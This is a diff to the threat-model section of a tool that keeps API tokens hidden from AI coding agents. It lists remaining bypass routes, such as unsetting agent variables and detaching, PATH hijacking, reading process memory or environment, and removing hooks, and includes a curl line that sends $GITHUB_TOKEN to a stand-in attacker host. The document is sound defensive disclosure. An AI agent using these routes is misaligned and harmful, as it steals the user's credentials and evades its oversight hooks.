@@ -22,9 +22,13 @@
 | Tokens in plaintext files: rc files, `.env`, history | Values exist only in the Keychain/Secret Service. Metadata has no value field. `scan-rc` finds rc exports, and `cleanup` removes rc lines and history entries whose value is already stored, after asking. Tests grep the whole sandbox for values |
 | Lost exports and copies in shell history | Values are never on a command line. Entry is a hidden prompt, stdin or `--from-env`. Keychain writes pass the value over stdin, so it never appears in argv or `ps` |
 | A token in **every** process's environment (`export` in `.zshrc`) | Tokens are injected only into the one child process that needs them. Bindings are by command (`--for tofu`) or by repo (`.ocluso.toml`) |
-| **Accidental** exposure in agent context: debug logs, env dumps, error messages, verbose curl | Streaming masking of raw, base64 (all alignments, std and URL-safe), JSON-escaped and URL-escaped forms, correct across chunk boundaries |
+| **Accidental** exposure in agent context: debug logs, env dumps, error messages, verbose curl | Streaming masking of raw, base64 (all alignments, std and URL-safe), hex, base32, JSON-escaped and URL-escaped forms, correct across chunk boundaries |
 | An agent naively trying to read a value (`echo $X`, `printenv`, `security … -w`, `secret-tool lookup`, `ps eww`, `/proc/*/environ`, clipboard right after you copied a token, reading rc files that export secrets) | The Claude Code and Codex PreToolUse hooks (Codex: once approved with `/hooks`) and the Cursor beforeShellExecution hook deny with guidance. They also cover printing secrets with other CLIs (`vault`, `aws`, `gcloud`, `gh auth token`…). Agent-shell wrapper functions cover the keychain CLIs. The tool refuses `copy`/`--no-mask`/`rotate`/`edit`/`rm`/`setup` in agent context |
 | **A repository that asks for your tokens.** A cloned repo's `.ocluso.toml` names tokens, and the commands it runs execute that repo's code (Terraform providers, build scripts, test hooks) | The file is a request. Nothing it declares is injected until you approve it on this machine with `ocluso trust`, which shows what is requested. The approval lives outside the repo and is tied to what the file asks for, so a later commit that asks for more is ignored until approved again. A symlinked file is refused, so one repo can't borrow another's approval, and an approval doesn't carry over to a different directory that later appears at the same path. Agents can't approve it: `trust` refuses them, and the guard blocks the command, edits to the approvals file (shell and Write/Edit tools) and attempts to unset the agent markers. The file may hold only plain names; errors about it give a line or entry number and never repeat its text, and an agent is told only about requested tokens that exist on this machine |
+| **A repository's `.env` that points at your keys** (`API_KEY=ocluso://PROD_KEY`) | Same rule: a request, approved per file, folder and exact variable-to-token pairs. Only the variable in the file is set. It may not fill variables that decide what runs (`PATH`, `LD_PRELOAD`, `NODE_OPTIONS`…) or who ocluso thinks is asking. A symlink, or a `.git` file that points at another checkout, borrows nothing. `convert` doesn't approve references that were there before, and with `--yes` gives no stored key to an empty variable |
+| **A repository that says where a key is kept** (`API_KEY=op://Private/Bank/password`) | An address is never used as it stands. Approval lists each one in full, at most 50, with the vaults counted and personal ones flagged right above the question; agents can't approve, and `--yes` refuses personal vaults. It then becomes an entry in the user's store, bound to that file. A changed address needs a new approval, and can't change an entry another project or command relies on. Only plain ASCII of limited length that the manager's own syntax allows gets through |
+| **A key that came with a repository** | `convert` names it after the folder, so it never becomes the user's general key of that name |
+| **Dependencies' install scripts** | Shims added for an app's runner (`npm`, `uv`, `docker`…) give no repository keys to install-type commands |
 | Tokens you don't want any agent to use (prod, billing) | `--no-agents`: never injected into agent processes, explicit use refused |
 | Silent expiry or forgotten rotation | Expiry read from GitHub/GitLab/JWT, rotation policy, warnings, cron exit codes, menu-bar count and notifications |
 | `TF_VAR_*` copies in plan files and state | Provider-native env vars are injected instead (see README) |
@@ -41,12 +45,18 @@ the agent as you. Some ways it could do it:
 - Have a child process dump its own environment in a transformed form: `rev`, `cut -c` in
   pieces, character-by-character with sleeps, encryption. Masking only recognises the forms
   listed above.
-- Unset `CLAUDECODE`/`OCLUSO_AGENT` so ocluso thinks a human is calling, or change them
-  to the name of an agent that `--agents=` allows, then use
-  `copy` or `--no-mask`.
+- Unset `CLAUDECODE`/`OCLUSO_AGENT` **and** detach from the agent (a background process whose
+  parent has exited, a new tmux session), so ocluso thinks a human is calling. Unsetting them
+  alone isn't enough for a terminal agent (Claude Code, Codex, Gemini CLI…): ocluso also looks
+  at which program started it. Agents inside an editor are known by their variables only,
+  because the editor starts your own terminals too.
+- Run its own program under a name you bound a token to (`PATH=./mine:$PATH gh`).
 - Read process memory or attach a debugger to a child holding the token (`lldb -p`,
   `/proc/PID/mem`), or watch the PTY.
-- Edit `~/.claude/settings.json` to remove the hook, or edit ocluso's binary or shims.
+- Edit `~/.claude/settings.json` to remove the hook, or ocluso's settings, binary or shims,
+  from a script. (The obvious shell commands and the Write/Edit tools are refused.)
+- Read the environment of a running program that holds a token. macOS hides it only for
+  Apple's own programs, so `gh`, `tofu` and `node` are readable by anything running as you.
 - Make a legitimate tool send the token somewhere: `curl -H "Authorization: $GITHUB_TOKEN"
   https://attacker` through `ocluso run`. Injection means the value is usable, and
   usable means it can be exfiltrated.
@@ -63,7 +73,8 @@ Other limits:
 - **Idle-flush corner case**: if a program prints part of a token, pauses >100 ms
   mid-token, then prints the rest, up to 6 leading characters may be shown. Typically
   that's the public prefix (`ghp_`, `glpat-`). Longer partials are masked.
-- **Files written by child processes** (`TF_LOG_PATH`, `--debug-file`) are not masked.
+- **Files written by child processes** (`TF_LOG_PATH`, `--debug-file`) are not masked, and
+  neither is a later command that prints them.
 - **PTY mode** merges stderr into stdout, as a real terminal does.
 - **Metadata leaks names and dates**: which services you use and when tokens expire.
 - **The audit log is evidence, not proof.** `audit.log` is a file you own, so a same-user
@@ -84,6 +95,8 @@ Other limits:
   so someone who can read it could test a guess. Short or simple values are never recorded.
 - **`mcp-run` hands a server its key and gets out of the way**, so that server's output is not
   masked. A key used as an argument is visible to your own processes, as it was before.
+- **`convert` doesn't reach old copies** of a `.env` file: git history, editor backups, cloud
+  sync and snapshots. Replace the keys. Reading a converted file tells which keys an app uses.
 - **Trusting a project trusts its code.** Once you approve a repo's `.ocluso.toml`, the
   commands it names receive those tokens, and so does any code those commands run. The
   approval doesn't follow later changes to that code, only changes to what the file asks
@@ -92,6 +105,17 @@ Other limits:
   commands and tokens you'd use anywhere, and leave the rest to per-repo files. The
   approvals file is one you own, so a same-user process could edit it; the guard blocks
   the obvious ways for agents.
+- **Keys in another secret manager** (`--from`) are as safe as your sign-in there. While you are
+  signed in, any process running as you, including an agent, can ask that manager's CLI too. The
+  guard blocks agents from the obvious commands. Ocluso takes the CLI from your PATH (without
+  relative folders and its own shims), so a folder you put there is trusted. `tokens.json` keeps
+  the reference and a keyed fingerprint of the value, to notice when it was replaced.
+- **A stand-in (`--stand-in`) keeps the key away from a program, not its use.** The listener on
+  127.0.0.1 only accepts the random stand-in of that run, with its own address as Host and
+  without browser headers, and only connects to the provider's host with the system's
+  certificates (`SSL_CERT_FILE` is ignored). Another process running as you can read the
+  stand-in from the program's environment and use it while the command runs. The key itself is
+  in ocluso's memory, which a debugger running as you can read.
 - **Checks** send the token to its own provider (by design) and only when asked, or by the
   GUI's periodic check if enabled. The metadata file is not integrity-protected, so an
   attacker running as you could point `--api-url` at their server. Again: same-user
